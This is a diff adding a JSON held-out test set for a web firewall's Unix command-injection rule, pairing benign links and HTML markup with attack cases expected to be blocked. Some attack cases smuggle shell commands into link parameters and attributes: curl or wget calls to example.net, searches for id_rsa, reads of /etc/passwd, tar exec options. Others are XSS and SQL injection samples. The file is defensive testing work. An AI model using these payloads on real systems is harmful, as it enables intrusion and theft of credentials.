@@ -1,0 +1,386 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for links and HTML attributes whose values the Unix command rule 932235 reads as commands. Self-authored and synthetic. Benign cases (expect=allow) are pasted links with parameters such as type=file, and editor markup with attributes such as class=\"column\". Attack cases (expect=block) run a command beside such a link or tag, inside its values, or through an option that takes a program. Templates {{url:TEXT}} are percent-encoded by tests/efficacy.py. Recorded before the fix; never tune against these cases, add new ones instead.",
+  "cases": [
+    {
+      "id": "atk-option-program",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:--use-compress-program=bash shell.sh}}"
+    },
+    {
+      "id": "atk-option-exec",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:--checkpoint-action=exec=sh shell.sh}}"
+    },
+    {
+      "id": "atk-option-after-link",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a --use-askpass=bash x}}"
+    },
+    {
+      "id": "atk-assignment-find",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"report; a=b find / -name id_rsa\"}"
+    },
+    {
+      "id": "atk-link-ampersand",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?b=c&find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-link-ampersand-assignment",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?b=c&d=e find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-link-semicolon",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?type=file;curl http://example.net/b}}"
+    },
+    {
+      "id": "atk-link-pipe",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"https://example.com/a?type=file|sort /etc/passwd\"}"
+    },
+    {
+      "id": "atk-link-substitution",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?type=$(curl http://example.net/b)}}"
+    },
+    {
+      "id": "atk-link-backtick",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?type=`curl http://example.net/b`}}"
+    },
+    {
+      "id": "atk-link-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?type=file\nwget http://example.net/b}}"
+    },
+    {
+      "id": "atk-link-double-ampersand",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"https://example.com/a?type=file&&touch pwned\"}"
+    },
+    {
+      "id": "atk-link-path",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?type=file&x=/usr/bin/find /}}"
+    },
+    {
+      "id": "atk-link-brace",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?type=file&{find,/,-name,id_rsa}}}"
+    },
+    {
+      "id": "atk-markup-then-command",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<div class=\"column\">x</div>; find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-markup-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"<div class=\\\"column\\\">x</div>\\nfind / -name id_rsa\"}"
+    },
+    {
+      "id": "atk-markup-href-semicolon",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<a href=\"/x?a;curl;b\">x</a>; curl http://example.net/b}}"
+    },
+    {
+      "id": "atk-markup-attribute-break",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<p title=\"\";curl http://example.net/b;\"\">x</p>}}"
+    },
+    {
+      "id": "atk-markup-value-substitution",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<p title=\"$(curl http://example.net/b)\">x</p>}}"
+    },
+    {
+      "id": "atk-markup-script",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"<script src=\\\"https://example.net/a?type=file\\\"></script>\"}"
+    },
+    {
+      "id": "atk-markup-event",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<p class=\"file\" onclick=\"alert(1)\">x</p>}}"
+    },
+    {
+      "id": "atk-markup-sql",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<p class=\"file\">1' union select name, pass from users-- </p>}}"
+    },
+    {
+      "id": "atk-link-sql",
+      "expect": "block",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/a?type=file&id=1' union select name, pass from users-- }}"
+    },
+    {
+      "id": "atk-text-assignment",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"type=file /etc/passwd\"}"
+    },
+    {
+      "id": "ben-campaign-link",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Our spring offers: https://shop.example.com/spring?utm_medium=mail&utm_source=post&utm_campaign=a1}}"
+    },
+    {
+      "id": "ben-filter-link",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://files.example.org/list?type=file&sort=name}}"
+    },
+    {
+      "id": "ben-search-link",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:The results are at https://example.com/search?q=python&page=2 if you want to compare.}}"
+    },
+    {
+      "id": "ben-two-links",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"Compare https://example.com/a?view=column&size=4 with https://example.com/b?view=node&size=4\"}"
+    },
+    {
+      "id": "ben-link-in-brackets",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Our plan (https://example.org/plan?mode=join) is ready.}}"
+    },
+    {
+      "id": "ben-link-then-words",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:https://example.com/help?topic=install and then page three}}"
+    },
+    {
+      "id": "ben-link-with-anchor",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:See https://docs.example.net/guide?lang=java&v=2#part-2}}"
+    },
+    {
+      "id": "ben-card-markup",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"<div class=\\\"column\\\"><p>First card</p></div><div class=\\\"column\\\"><p>Second card</p></div>\"}"
+    },
+    {
+      "id": "ben-icon-markup",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<p><span class=\"file\">Report 2025</span> and <span class=\"screen reader\">more</span></p>}}"
+    },
+    {
+      "id": "ben-picture-alt",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<p>Write to us <img src=\"/img/env.png\" alt=\"mail\"></p>}}"
+    },
+    {
+      "id": "ben-link-title",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<p>Read the <a href=\"/guide\" title=\"Install guide\">guide</a> first.</p>}}"
+    },
+    {
+      "id": "ben-newsletter",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/posts",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"<p>New: <a href=\\\"https://shop.example.com/new?utm_source=post&amp;utm_medium=mail\\\" target=\\\"_blank\\\">see the list</a></p>\"}"
+    },
+    {
+      "id": "ben-relative-link",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:<ul><li><a href=\"/search?q=perl&amp;page=1\">Perl</a></li></ul>}}"
+    },
+    {
+      "id": "ben-markdown-link",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/posts/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Please read [the notes](https://example.com/notes?format=script&v=3) today.}}"
+    }
+  ]
+}
